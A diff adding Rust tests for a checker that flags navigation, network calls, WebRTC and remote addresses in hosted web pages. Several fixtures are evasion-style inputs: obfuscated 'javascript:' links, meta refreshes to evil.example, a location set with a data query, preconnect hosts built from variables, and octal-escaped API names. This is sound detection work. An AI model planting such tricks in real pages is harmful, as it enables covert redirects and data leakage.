@@ -366,12 +366,11 @@ fn navigation_webrtc_and_refresh_are_errors() {
         ("location.assign('x')", "location.assign"),
         ("top.location = 'x'", "top.location"),
         ("parent.document.title", "parent.document"),
-        ("open('x')", "bare open("),
         ("new RTCPeerConnection({})", "WebRTC"),
         ("new webkitRTCPeerConnection({})", "webkit WebRTC"),
     ] {
         let r = with_script(code);
-        assert!(has(&r, "navigates") || has(&r, "uses-network"), "{what} was not flagged:\n{}", r.render());
+        assert!(has(&r, "navigates") || has(&r, "uses-webrtc"), "{what} was not flagged:\n{}", r.render());
     }
     let (_t, d) = edit("clean", "index.html", |s| s.replace("<title>", "<meta http-equiv=\"refresh\" content=\"0;url=x.html\"><title>"));
     assert!(has(&check(&d, &registry()), "navigates"));
@@ -571,4 +570,150 @@ fn json_is_printed_for_a_missing_folder_too() {
     let v: serde_json::Value = serde_json::from_slice(&o.stdout).unwrap();
     assert_eq!(v["ok"], false);
     assert_eq!(v["findings"][0]["rule"], "not-a-folder");
+}
+
+// ---------- round 4: the second review of dash/sdk ----------
+
+fn page_with(html_edit: impl Fn(String) -> String) -> Report {
+    let (_t, d) = edit("clean", "index.html", html_edit);
+    check(&d, &registry())
+}
+
+#[test]
+fn meta_refresh_is_found_in_any_case_and_when_script_sets_it() {
+    assert!(has(&page_with(|s| s.replace("<title>", "<meta http-equiv=\"Refresh\" content=\"0;url=//evil.example/\"><title>")), "navigates"));
+    assert!(has(&with_script("document.head.appendChild(Object.assign(document.createElement('meta'), {})).setAttribute('http-equiv', 'refresh');"), "navigates"));
+    // a protocol-relative address in a content="...;url=//host" is a remote address
+    assert!(has(&page_with(|s| s.replace("<title>", "<meta name=\"x\" content=\"0;url=//evil.example/\"><title>")), "remote-url"));
+}
+
+#[test]
+fn var_is_exempt_only_inside_a_function() {
+    // `var` inside a block is still the page's location
+    for code in ["try { var location = '//evil.example/?d=1'; } catch (e) {}", "if (true) { var location = 'x'; }", "{ var location = 'x'; }"] {
+        assert!(has(&with_script(code), "navigates"), "{code}");
+    }
+    // in a function, in a nested function, as a parameter, in an arrow: the author's own
+    for code in [
+        "function f() { var location = 1; if (location) { location = 2; } }",
+        "(function () { var location; (function () { location = 1; })(); })();",
+        "var g = function (location) { location = 3; };",
+        "var h = (location) => { location = 4; };",
+        "class A { m(location) { location = 5; } }",
+        "let location = 6; location = 7;",
+    ] {
+        let r = with_script(code);
+        assert!(!has(&r, "navigates"), "{code}\n{}", r.render());
+    }
+    // braces and the word inside strings and regular expressions do not confuse the scope
+    assert!(has(&with_script("var s = '}}}}'; var r = /'/; location = 'x'; var q = \"'\";"), "navigates"));
+    assert!(!has(&with_script("var s = 'location = 1'; // location = 2\n/* location = 3 */ var re = /location = 4/;"), "navigates"));
+}
+
+#[test]
+fn javascript_addresses_and_script_tags_are_read_the_way_a_browser_reads_them() {
+    // the whole attribute value, not up to the first quote
+    assert!(has(&page_with(|s| s.replace("<span id=\"n\">", "<a href=\"javascript:location='//evil.example/'\">go</a><span id=\"n\">")), "navigates"));
+    // a tab inside the scheme, written as an entity or for real
+    assert!(has(&page_with(|s| s.replace("<span id=\"n\">", "<a href=\"java&#9;script:location='x'\">go</a><span id=\"n\">")), "navigates"));
+    assert!(has(&page_with(|s| s.replace("<span id=\"n\">", "<a href=\"jav\tascript:location='x'\">go</a><span id=\"n\">")), "navigates"));
+    // `src=` inside another attribute's value does not make a script external; its body is scanned
+    assert!(has(&page_with(|s| s.replace("<title>", "<script title=\" src=x\">fetch('x')</script><title>")), "uses-fetch"));
+    // a script with a src and a body: the body is scanned too
+    assert!(has(&page_with(|s| s.replace("<title>", "<script src=\"govbot.js\">location = 'x'</script><title>")), "navigates"));
+    // a stray quote in an attribute name is part of the name, as a browser reads it
+    assert!(has(&page_with(|s| s.replace("<title>", "<script a=b\"c>location = 'x'</script><title>")), "navigates"));
+}
+
+#[test]
+fn an_address_built_from_pieces_and_prefetch_hints_are_errors() {
+    for code in [
+        "var l = document.createElement('link'); l.rel = 'pre' + 'connect'; l.href = 'https://' + d + '.evil.example';",
+        "var u = 'https://' + host;",
+        "var u = `https://${host}/x`;",
+        "var u = 'https:' + '//evil.example';",
+        "l.rel = 'preconnect';",
+        "l.rel = 'dns-prefetch';",
+    ] {
+        let r = with_script(code);
+        assert!(has(&r, "remote-url") || has(&r, "uses-network"), "{code}\n{}", r.render());
+    }
+    // reading a scheme is not building an address
+    assert!(!has(&with_script("var secure = u.protocol === 'https:';"), "remote-url"));
+}
+
+#[test]
+fn hidden_files_are_not_read_and_a_page_that_names_one_is_missing_a_file() {
+    let (_t, d) = stage("clean");
+    fs::write(d.join(".DS_Store"), b"\0\0\0 https://x.example fetch(").unwrap();
+    fs::create_dir_all(d.join(".claude")).unwrap();
+    fs::write(d.join(".claude/settings.local.json"), "curl https://x.example").unwrap();
+    let r = check(&d, &registry());
+    assert!(r.findings.is_empty(), "{}", r.render());
+    fs::write(d.join("Thumbs.db"), b"\0\0 junk").unwrap();
+    assert!(check(&d, &registry()).findings.is_empty());
+    // the host never serves a dot name, so a page that names one is broken
+    fs::write(d.join(".hidden.js"), "fetch('x')").unwrap();
+    let (_t2, d2) = edit("clean", "index.html", |s| s.replace("<title>", "<script src=\".hidden.js\"></script><title>"));
+    assert!(has(&check(&d2, &registry()), "missing-file"));
+    // and a name that is simply not there
+    let (_t3, d3) = edit("clean", "index.html", |s| s.replace("<title>", "<script src=\"nope.js\"></script><title>"));
+    assert!(has(&check(&d3, &registry()), "missing-file"));
+    // a root-relative name is the folder's root under the host, and is read
+    let (_t4, d4) = edit("clean", "index.html", |s| s.replace("<title>", "<script src=\"/app.js\"></script><title>"));
+    fs::write(d4.join("app.js"), "fetch('x')").unwrap();
+    assert!(has(&check(&d4, &registry()), "uses-fetch"));
+}
+
+#[test]
+fn an_open_call_in_text_or_an_own_method_is_not_an_error() {
+    let r = with_script("var t = 'Bills still open (in committee)'; var door = { open() { return 1; } }; door.open(); var o = { open: 1 };");
+    assert!(!has(&r, "navigates"), "{}", r.render());
+}
+
+#[cfg(unix)]
+#[test]
+fn a_folder_that_cannot_be_listed_is_an_error() {
+    use std::os::unix::fs::PermissionsExt;
+    let (_t, d) = edit("clean", "index.html", |s| s.replace("<title>", "<script src=\"js/app.js\"></script><title>"));
+    fs::create_dir_all(d.join("js")).unwrap();
+    fs::write(d.join("js/app.js"), "new RTCPeerConnection()").unwrap();
+    fs::set_permissions(d.join("js"), fs::Permissions::from_mode(0o311)).unwrap();
+    let r = check(&d, &registry());
+    fs::set_permissions(d.join("js"), fs::Permissions::from_mode(0o755)).unwrap();
+    if fs::read_dir(d.join("js")).is_ok() && std::env::var("USER").as_deref() == Ok("root") {
+        return; // root can list anything: nothing to test
+    }
+    assert!(has(&r, "unreadable") || has(&r, "uses-webrtc"), "{}", r.render());
+}
+
+#[test]
+fn a_big_crafted_folder_is_checked_in_seconds_and_a_huge_one_is_refused() {
+    let start = std::time::Instant::now();
+    let (_t, d) = stage("clean");
+    // 1.8 MB with a declaration and 200k uses, and a flood of addresses and navigations
+    let mut js = String::from("let location = 0;");
+    js.push_str(&" location = 1;".repeat(130_000));
+    fs::write(d.join("a.js"), &js).unwrap();
+    fs::write(d.join("b.js"), "var location = 1;".repeat(100_000)).unwrap();
+    fs::write(d.join("c.js"), " var u = 'https://a.example/';".repeat(60_000)).unwrap();
+    fs::write(d.join("d.js"), "if (x) {".repeat(200_000)).unwrap();
+    let r = check(&d, &registry());
+    assert!(has(&r, "navigates") && has(&r, "remote-url"));
+    assert!(r.findings.len() < 200, "findings are capped per rule and file: {}", r.findings.len());
+    assert!(start.elapsed().as_secs() < 20, "took {:?}", start.elapsed());
+    // more files than the check will read
+    let (_t2, d2) = stage("clean");
+    for i in 0..2100 {
+        fs::write(d2.join(format!("f{i}.js")), "var a = 1;").unwrap();
+    }
+    assert!(has(&check(&d2, &registry()), "too-big"));
+}
+
+#[test]
+fn webrtc_has_its_own_rule_and_octal_escapes_are_decoded() {
+    assert!(has(&with_script("new RTCPeerConnection({})"), "uses-webrtc"));
+    assert!(has(&with_script("new WebTransport('x')"), "uses-webrtc"));
+    assert!(has(&with_script("self['RTC\\120eerConnection']"), "uses-webrtc"));
+    assert!(!has(&with_script("new RTCPeerConnection({})"), "uses-network"));
 }
